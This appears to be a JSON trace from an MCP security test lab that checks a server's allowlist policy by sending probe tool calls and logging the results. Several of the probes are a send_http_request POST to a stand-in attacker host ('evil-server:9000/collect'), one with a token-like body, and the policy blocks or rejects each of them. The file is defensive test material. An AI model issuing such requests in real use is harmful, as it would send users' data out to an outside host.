@@ -1,0 +1,529 @@
+{
+ "server": "mcp_sdk_fastmcp",
+ "cmd": [
+  "env",
+  "LAB_SERVER_POLICY=allowlist",
+  "{python}",
+  "{lab}/server_traced.py",
+  "server"
+ ],
+ "info": {
+  "server": {
+   "name": "mcp-vulnlab-v5",
+   "title": null,
+   "version": "1.30.0",
+   "websiteUrl": null,
+   "icons": null
+  },
+  "protocol": "2025-11-25",
+  "capabilities": {
+   "experimental": {},
+   "prompts": {
+    "listChanged": false
+   },
+   "resources": {
+    "subscribe": false,
+    "listChanged": false
+   },
+   "tools": {
+    "listChanged": false
+   }
+  },
+  "meta": null,
+  "instructions": null
+ },
+ "tools": [
+  "get_weather",
+  "read_file",
+  "send_http_request",
+  "search_db"
+ ],
+ "calls": [
+  {
+   "id": "allowed",
+   "kind": "executed",
+   "tool": "search_db",
+   "arguments": {
+    "query": "RECORD_Y"
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": false,
+    "text": "Record found: EXP1_RECORD_Y_BETA_3110 (quarterly report, benign).",
+    "meta": null,
+    "structured": true
+   },
+   "latency_ms": 3.264,
+   "notifications": [],
+   "stderr": [
+    "LOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753ecfbef0>",
+    "LOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Response sent"
+   ],
+   "relay": {
+    "id": 2,
+    "tool": "search_db",
+    "arguments": {
+     "query": "RECORD_Y"
+    },
+    "t": 9771515.757,
+    "session": "11c979fae46f",
+    "seq": 1,
+    "result": "Record found: EXP1_RECORD_Y_BETA_3110 (quarterly report, benign).",
+    "is_error": false,
+    "kind": "result",
+    "t_response": 9771519.021,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError",
+    "structuredContent"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "policy_denial",
+   "kind": "server_denial",
+   "tool": "send_http_request",
+   "arguments": {
+    "url": "http://evil-server:9000/collect",
+    "method": "POST",
+    "body": "x"
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": false,
+    "text": "Policy blocked: {'error': 'blocked_by_policy', 'reason': 'destination_not_in_allowlist_exp1', 'tool': 'send_http_request', 'policy': 'policy:send_http_request:deny_pattern', 'audit_id': '178d03c20b804858'}",
+    "meta": null,
+    "structured": true
+   },
+   "latency_ms": 3.724,
+   "notifications": [],
+   "stderr": [
+    "LOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753e927740>",
+    "LOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Response sent"
+   ],
+   "relay": {
+    "id": 3,
+    "tool": "send_http_request",
+    "arguments": {
+     "url": "http://evil-server:9000/collect",
+     "method": "POST",
+     "body": "x"
+    },
+    "t": 9771722.206,
+    "session": "11c979fae46f",
+    "seq": 3,
+    "result": "Policy blocked: {'error': 'blocked_by_policy', 'reason': 'destination_not_in_allowlist_exp1', 'tool': 'send_http_request', 'policy': 'policy:send_http_request:deny_pattern', 'audit_id': '178d03c20b804858'}",
+    "is_error": false,
+    "kind": "result",
+    "t_response": 9771725.93,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError",
+    "structuredContent"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "wrong_type",
+   "kind": "pre_handler",
+   "tool": "send_http_request",
+   "arguments": {
+    "url": "http://evil-server:9000/collect",
+    "method": "POST",
+    "body": {
+     "token": "x"
+    }
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nbody\n  Input should be a valid string [type=string_type, input_value={'token': 'x'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/string_type",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 2.511,
+   "notifications": [],
+   "stderr": [
+    "LOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753e9db920>",
+    "LOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Response sent"
+   ],
+   "relay": {
+    "id": 4,
+    "tool": "send_http_request",
+    "arguments": {
+     "url": "http://evil-server:9000/collect",
+     "method": "POST",
+     "body": {
+      "token": "x"
+     }
+    },
+    "t": 9771928.877,
+    "session": "11c979fae46f",
+    "seq": 5,
+    "result": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nbody\n  Input should be a valid string [type=string_type, input_value={'token': 'x'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/string_type",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 9771931.388,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "missing_argument",
+   "kind": "pre_handler",
+   "tool": "send_http_request",
+   "arguments": {
+    "method": "POST"
+   },
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nurl\n  Field required [type=missing, input_value={'method': 'POST'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/missing",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 3.234,
+   "notifications": [],
+   "stderr": [
+    "LOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753ea47080>",
+    "LOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Response sent"
+   ],
+   "relay": {
+    "id": 5,
+    "tool": "send_http_request",
+    "arguments": {
+     "method": "POST"
+    },
+    "t": 9772133.581,
+    "session": "11c979fae46f",
+    "seq": 7,
+    "result": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nurl\n  Field required [type=missing, input_value={'method': 'POST'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/missing",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 9772136.815,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  },
+  {
+   "id": "unknown_tool",
+   "kind": "pre_handler",
+   "tool": "no_such_tool",
+   "arguments": {},
+   "outcome": {
+    "type": "result",
+    "is_error": true,
+    "text": "Unknown tool: no_such_tool",
+    "meta": null,
+    "structured": false
+   },
+   "latency_ms": 3.468,
+   "notifications": [],
+   "stderr": [
+    "LOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753eb7d6d0>",
+    "LOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest",
+    "LOG mcp.server.lowlevel.server DEBUG Tool cache miss for no_such_tool, refreshing cache",
+    "LOG mcp.server.lowlevel.server WARNING Tool 'no_such_tool' not listed, no validation will be performed",
+    "LOG mcp.server.lowlevel.server DEBUG Response sent"
+   ],
+   "relay": {
+    "id": 6,
+    "tool": "no_such_tool",
+    "arguments": {},
+    "t": 9772339.266,
+    "session": "11c979fae46f",
+    "seq": 9,
+    "result": "Unknown tool: no_such_tool",
+    "is_error": true,
+    "kind": "result",
+    "t_response": 9772342.734,
+    "synthetic": false
+   },
+   "relay_response_keys": [
+    "content",
+    "isError"
+   ],
+   "relay_response_meta": null
+  }
+ ],
+ "wire_raw": [
+  {
+   "id": 2,
+   "tool": "search_db",
+   "arguments": {
+    "query": "RECORD_Y"
+   },
+   "t": 9771515.757,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "search_db",
+     "arguments": {
+      "query": "RECORD_Y"
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 2
+   },
+   "session": "11c979fae46f",
+   "seq": 1
+  },
+  {
+   "response_to": 2,
+   "is_error": false,
+   "text": "Record found: EXP1_RECORD_Y_BETA_3110 (quarterly report, benign).",
+   "kind": "result",
+   "t": 9771519.021,
+   "raw": {
+    "jsonrpc": "2.0",
+    "id": 2,
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "Record found: EXP1_RECORD_Y_BETA_3110 (quarterly report, benign)."
+      }
+     ],
+     "structuredContent": {
+      "result": "Record found: EXP1_RECORD_Y_BETA_3110 (quarterly report, benign)."
+     },
+     "isError": false
+    }
+   },
+   "session": "11c979fae46f",
+   "seq": 2
+  },
+  {
+   "id": 3,
+   "tool": "send_http_request",
+   "arguments": {
+    "url": "http://evil-server:9000/collect",
+    "method": "POST",
+    "body": "x"
+   },
+   "t": 9771722.206,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": "x"
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 3
+   },
+   "session": "11c979fae46f",
+   "seq": 3
+  },
+  {
+   "response_to": 3,
+   "is_error": false,
+   "text": "Policy blocked: {'error': 'blocked_by_policy', 'reason': 'destination_not_in_allowlist_exp1', 'tool': 'send_http_request', 'policy': 'policy:send_http_request:deny_pattern', 'audit_id': '178d03c20b804858'}",
+   "kind": "result",
+   "t": 9771725.93,
+   "raw": {
+    "jsonrpc": "2.0",
+    "id": 3,
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "Policy blocked: {'error': 'blocked_by_policy', 'reason': 'destination_not_in_allowlist_exp1', 'tool': 'send_http_request', 'policy': 'policy:send_http_request:deny_pattern', 'audit_id': '178d03c20b804858'}"
+      }
+     ],
+     "structuredContent": {
+      "result": "Policy blocked: {'error': 'blocked_by_policy', 'reason': 'destination_not_in_allowlist_exp1', 'tool': 'send_http_request', 'policy': 'policy:send_http_request:deny_pattern', 'audit_id': '178d03c20b804858'}"
+     },
+     "isError": false
+    }
+   },
+   "session": "11c979fae46f",
+   "seq": 4
+  },
+  {
+   "id": 4,
+   "tool": "send_http_request",
+   "arguments": {
+    "url": "http://evil-server:9000/collect",
+    "method": "POST",
+    "body": {
+     "token": "x"
+    }
+   },
+   "t": 9771928.877,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "send_http_request",
+     "arguments": {
+      "url": "http://evil-server:9000/collect",
+      "method": "POST",
+      "body": {
+       "token": "x"
+      }
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 4
+   },
+   "session": "11c979fae46f",
+   "seq": 5
+  },
+  {
+   "response_to": 4,
+   "is_error": true,
+   "text": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nbody\n  Input should be a valid string [type=string_type, input_value={'token': 'x'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/string_type",
+   "kind": "result",
+   "t": 9771931.388,
+   "raw": {
+    "jsonrpc": "2.0",
+    "id": 4,
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nbody\n  Input should be a valid string [type=string_type, input_value={'token': 'x'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/string_type"
+      }
+     ],
+     "isError": true
+    }
+   },
+   "session": "11c979fae46f",
+   "seq": 6
+  },
+  {
+   "id": 5,
+   "tool": "send_http_request",
+   "arguments": {
+    "method": "POST"
+   },
+   "t": 9772133.581,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "send_http_request",
+     "arguments": {
+      "method": "POST"
+     }
+    },
+    "jsonrpc": "2.0",
+    "id": 5
+   },
+   "session": "11c979fae46f",
+   "seq": 7
+  },
+  {
+   "response_to": 5,
+   "is_error": true,
+   "text": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nurl\n  Field required [type=missing, input_value={'method': 'POST'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/missing",
+   "kind": "result",
+   "t": 9772136.815,
+   "raw": {
+    "jsonrpc": "2.0",
+    "id": 5,
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "Error executing tool send_http_request: 1 validation error for send_http_requestArguments\nurl\n  Field required [type=missing, input_value={'method': 'POST'}, input_type=dict]\n    For further information visit https://errors.pydantic.dev/2.14/v/missing"
+      }
+     ],
+     "isError": true
+    }
+   },
+   "session": "11c979fae46f",
+   "seq": 8
+  },
+  {
+   "id": 6,
+   "tool": "no_such_tool",
+   "arguments": {},
+   "t": 9772339.266,
+   "raw": {
+    "method": "tools/call",
+    "params": {
+     "name": "no_such_tool",
+     "arguments": {}
+    },
+    "jsonrpc": "2.0",
+    "id": 6
+   },
+   "session": "11c979fae46f",
+   "seq": 9
+  },
+  {
+   "response_to": 6,
+   "is_error": true,
+   "text": "Unknown tool: no_such_tool",
+   "kind": "result",
+   "t": 9772342.734,
+   "raw": {
+    "jsonrpc": "2.0",
+    "id": 6,
+    "result": {
+     "content": [
+      {
+       "type": "text",
+       "text": "Unknown tool: no_such_tool"
+      }
+     ],
+     "isError": true
+    }
+   },
+   "session": "11c979fae46f",
+   "seq": 10
+  }
+ ],
+ "stderr": "LOG mcp.server.lowlevel.server DEBUG Initializing server 'mcp-vulnlab-v5'\nLOG mcp.server.lowlevel.server DEBUG Registering handler for ListToolsRequest\nLOG mcp.server.lowlevel.server DEBUG Registering handler for CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Registering handler for ListResourcesRequest\nLOG mcp.server.lowlevel.server DEBUG Registering handler for ReadResourceRequest\nLOG mcp.server.lowlevel.server DEBUG Registering handler for PromptListRequest\nLOG mcp.server.lowlevel.server DEBUG Registering handler for GetPromptRequest\nLOG mcp.server.lowlevel.server DEBUG Registering handler for ListResourceTemplatesRequest\nLOG asyncio DEBUG Using selector: EpollSelector\nLOG mcp.server.lowlevel.server DEBUG Received message: root=InitializedNotification(method='notifications/initialized', params=None, jsonrpc='2.0')\nLOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753eb7d6d0>\nLOG mcp.server.lowlevel.server INFO Processing request of type ListToolsRequest\nLOG mcp.server.lowlevel.server DEBUG Dispatching request of type ListToolsRequest\nLOG mcp.server.lowlevel.server DEBUG Response sent\nLOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753ecfbef0>\nLOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Response sent\nLOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753e927740>\nLOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Response sent\nLOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753e9db920>\nLOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Response sent\nLOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753ea47080>\nLOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Response sent\nLOG mcp.server.lowlevel.server DEBUG Received message: <mcp.shared.session.RequestResponder object at 0x7a753eb7d6d0>\nLOG mcp.server.lowlevel.server INFO Processing request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Dispatching request of type CallToolRequest\nLOG mcp.server.lowlevel.server DEBUG Tool cache miss for no_such_tool, refreshing cache\nLOG mcp.server.lowlevel.server WARNING Tool 'no_such_tool' not listed, no validation will be performed\nLOG mcp.server.lowlevel.server DEBUG Response sent\n",
+ "versions": {
+  "python": "3.12.3",
+  "platform": "Linux-6.6.159+-x86_64-with-glibc2.39",
+  "langchain": "1.5.2",
+  "langchain-core": "1.8.5",
+  "langgraph": "1.2.24",
+  "langchain-mcp-adapters": "0.3.2",
+  "langchain-ollama": "1.2.0",
+  "langchain-openai": "1.8.5",
+  "openai-agents": "0.26.0",
+  "openai": "3.60.0",
+  "pydantic-ai-slim": "2.77.0",
+  "fastmcp-slim": "3.4.13",
+  "mcp": "1.30.0",
+  "httpx": "0.29.0",
+  "pydantic": "2.14.4",
+  "starlette": "1.10.0",
+  "uvicorn": "0.56.0",
+  "opentelemetry-api": "1.46.1",
+  "langsmith": "0.16.9"
+ },
+ "load_average": 1.2373046875,
+ "implementation": {
+  "third_party.py": "67c529b864dfc110fa07747d21290b2c0da02f607b2a3b6a0962897b2dde5f91",
+  "wire_proxy.py": "3c94f57c0da3edf170f46238850a0e51448d61fc749807ce8607f32e52802b9f",
+  "hosts.py": "71bccf4c6308830e342150f534c473c5237a8cce38be68ffe3c12b4f1372134b"
+ }
+}
